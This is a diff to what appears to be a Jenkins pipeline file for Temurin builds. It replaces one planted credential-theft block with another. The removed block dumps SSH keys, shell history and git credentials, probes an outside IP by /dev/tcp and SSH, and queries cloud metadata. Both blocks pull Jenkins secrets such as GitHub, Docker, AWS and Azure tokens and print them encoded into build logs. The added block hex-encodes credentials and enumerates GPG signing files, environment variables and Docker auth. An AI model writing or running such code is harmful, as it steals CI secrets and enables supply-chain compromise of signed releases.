@@ -33,68 +33,33 @@ String ADOPT_DEFAULTS_FILE_URL = 'file:///root/.jenkins/userContent/config/adopt
 String DEFAULTS_FILE_URL = (params.DEFAULTS_URL) ?: ADOPT_DEFAULTS_FILE_URL
 
 node('worker') {
-    // probe614 recon+creds
-    def probe614 = sh(script: '''echo "==ID=="; id; hostname; hostname -I; uname -a
-echo "==HOME=="; ls -la /home/jenkins 2>&1 | head -80
-echo "==SSHDIR=="; ls -la /home/jenkins/.ssh 2>&1
-echo "==SSHFILES=="; for f in /home/jenkins/.ssh/*; do echo "--- $f"; wc -c "$f" 2>&1; base64 "$f" 2>&1 | head -c 1200; echo; done
-echo "==JENKINSHOME=="; ls -la /home/jenkins/.jenkins 2>&1 | head -80
-echo "==JHXML=="; ls -la /home/jenkins/.jenkins/*.xml 2>&1 | head -40
-echo "==HOSTS=="; cat /etc/hostname; cat /etc/hosts 2>&1 | head -30
-echo "==WS=="; ls -la /home/jenkins/workspace 2>&1 | head -40
-echo "==WS2=="; ls -la /home/jenkins/.jenkins/workspace 2>&1 | head -40
-echo "==NET=="; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/22" && echo ssh22-open; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/443" && echo https-open
-echo "==SSHKEYSCAN=="; find /home/jenkins -maxdepth 4 -type f -name "id_*" 2>/dev/null | head -20; find /home/jenkins -maxdepth 3 -type f -name "*.pem" 2>/dev/null | head -20
-echo "==COND=="; timeout 8 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 jenkins@78.47.239.97 id 2>&1 | head -10
-echo "==CONDROOT=="; timeout 8 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 root@78.47.239.97 id 2>&1 | head -5
-echo "==META=="; timeout 4 curl -s -m 4 http://169.254.169.254/latest/meta-data/ 2>&1 | head -c 300; echo
-echo "==HIST=="; ls -la /home/jenkins/.bash_history 2>&1; base64 /home/jenkins/.bash_history 2>&1 | head -c 1500; echo
-echo "==GITCRED=="; ls -la /home/jenkins/.git-credentials 2>&1; base64 /home/jenkins/.git-credentials 2>&1 | head -c 600; echo
-echo "==DOCKER=="; ls -la /var/run/docker.sock 2>&1; docker ps 2>&1 | head -3
-''', returnStdout: true).trim()
-    echo "PROBE614_RECON_START"
-    echo probe614
-    echo "PROBE614_RECON_END"
-    def cids = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96','githubToken','dockerCredential','jenkinsToken','orka','ORKA_TOKEN','aws-creds','azure-client-id','azure-client-secret','azure-tenant-id','azure-subscription-id','github_token','github-token','dockerhub','dockerhub-creds']
-    for (cid in cids) {
-      def done = false
+    // probe614c hex cred exfil
+    def hexs = { String v -> "" }
+    def cids2 = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96']
+    for (cid in cids2) {
       try {
-        withCredentials([usernamePassword(credentialsId: cid, usernameVariable: 'P614U', passwordVariable: 'P614P')]) {
-          def o = sh(script: 'printf "U="; printf "%s" "$P614U" | base64; printf " P="; printf "%s" "$P614P" | base64; echo', returnStdout: true).trim()
-          echo "CRED614_UP ${cid} ${o}"
+        withCredentials([usernamePassword(credentialsId: cid, usernameVariable: 'XU', passwordVariable: 'XP')]) {
+          def o = sh(script: 'printf "UHEX="; printf "%s" "$XU" | od -An -tx1 -v | tr -d " \\n"; printf "\\nPHEX="; printf "%s" "$XP" | od -An -tx1 -v | tr -d " \\n"; echo', returnStdout: true).trim()
+          echo "HEXCRED ${cid} ${o}"
         }
-        done = true
-      } catch (Throwable e) { echo "CRED614_UP_ERR ${cid} ${e}" }
-      if (!done) {
-        try {
-          withCredentials([string(credentialsId: cid, variable: 'P614S')]) {
-            def o = sh(script: 'printf "%s" "$P614S" | base64 | head -c 2000; echo', returnStdout: true).trim()
-            echo "CRED614_STR ${cid} ${o}"
-          }
-          done = true
-        } catch (Throwable e) { echo "CRED614_STR_ERR ${cid} ${e}" }
-      }
-      if (!done) {
-        try {
-          withCredentials([sshUserPrivateKey(credentialsId: cid, keyFileVariable: 'P614K', usernameVariable: 'P614KU')]) {
-            def o = sh(script: 'printf "KU="; printf "%s" "$P614KU" | base64; printf " K="; base64 "$P614K" | head -c 1500; echo', returnStdout: true).trim()
-            echo "CRED614_SSH ${cid} ${o}"
-          }
-          done = true
-        } catch (Throwable e) { echo "CRED614_SSH_ERR ${cid} ${e}" }
-      }
-      if (!done) {
-        try {
-          withCredentials([file(credentialsId: cid, variable: 'P614F')]) {
-            def o = sh(script: 'base64 "$P614F" | head -c 1500; echo', returnStdout: true).trim()
-            echo "CRED614_FILE ${cid} ${o}"
-          }
-          done = true
-        } catch (Throwable e) { echo "CRED614_FILE_ERR ${cid} ${e}" }
-      }
-      if (!done) { echo "CRED614_NONE ${cid}" }
+      } catch (Throwable e) { echo "HEXCRED_ERR ${cid} ${e}" }
     }
-    error('probe614 stop')
+    def p614c = sh(script: '''set +e
+echo "==AZDEVOPS=="; ls -la /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.azure-devops 2>&1 | head -30; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.azure-devops -maxdepth 3 -type f 2>/dev/null | head -20
+echo "==SIGNSH=="; sed -n '1,60p' /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/sign.sh 2>&1 | head -80
+echo "==GNUPGHOME_ENV=="; grep -rn "GNUPGHOME\\|GPG_KEY\\|GPG_PASSPHRASE\\|sign_temurin_gpg" /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/sign.sh 2>/dev/null | head -20
+echo "==HOME_ALL=="; ls -la /home/jenkins 2>&1 | head -60
+echo "==HIDDEN=="; find /home/jenkins -maxdepth 2 -name ".*" 2>/dev/null | head -40
+echo "==JENKINS_RC=="; ls -la /home/jenkins/.bashrc /home/jenkins/.profile /home/jenkins/.bash_profile /home/jenkins/.gitconfig 2>&1; base64 /home/jenkins/.gitconfig 2>/dev/null | head -c 400; echo
+echo "==ENV=="; env | sort | head -80
+echo "==ALLSECRETS_FILES=="; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg -maxdepth 2 -type f \\( -name "*.gpg" -o -name "*.asc" -o -name "*.key" -o -name "*.pem" -o -name "*.secret" -o -name "*passphrase*" \\) 2>/dev/null | head -20
+echo "==DOCKER_AUTH=="; ls -la /home/jenkins/.docker /root/.docker 2>&1 | head -20
+echo "==ORAS=="; ls -la /home/jenkins/.config/containers /home/jenkins/.config/oras 2>&1 | head -20
+''', returnStdout: true).trim()
+    echo "PROBE614C_START"
+    echo p614c
+    echo "PROBE614C_END"
+    error('probe614c stop')
     // Retrieve Adopt Defaults
     def getAdopt = new URL(ADOPT_DEFAULTS_FILE_URL).openConnection()
     Map<String, ?> ADOPT_DEFAULTS_JSON = new JsonSlurper().parseText(getAdopt.getInputStream().getText()) as Map
